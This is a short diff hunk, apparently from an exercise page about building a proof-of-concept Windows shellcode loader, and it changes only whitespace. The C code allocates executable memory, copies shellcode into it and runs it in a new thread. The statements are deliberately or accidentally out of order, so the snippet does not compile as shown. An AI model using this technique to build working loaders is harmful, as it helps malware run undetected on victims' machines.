@@ -111,17 +111,14 @@ Use the supplied code for the Windows APIs you need and place it in the POC in t
     // The returned handle of the created thread is stored in hThread
     HANDLE hThread = CreateThread(NULL, 0, ExecuteShellcode, exec, 0, NULL);
 
-
     // Copy the shellcode into the allocated memory region using WriteProcessMemory
     SIZE_T bytesWritten;
     WriteProcessMemory(GetCurrentProcess(), exec, code, sizeof(code), &bytesWritten);
 
-
     // Allocate Virtual Memory with PAGE_EXECUTE_READWRITE permissions to store the shellcode
     // 'exec' will hold the base address of the allocated memory region
     void* exec = VirtualAlloc(0, sizeof(code), MEM_COMMIT, PAGE_EXECUTE_READWRITE);
-
-    
+   
     // Wait for the shellcode execution thread to finish executing
     // This ensures the main thread doesn't exit before the shellcode has finished running
     WaitForSingleObject(hThread, INFINITE);
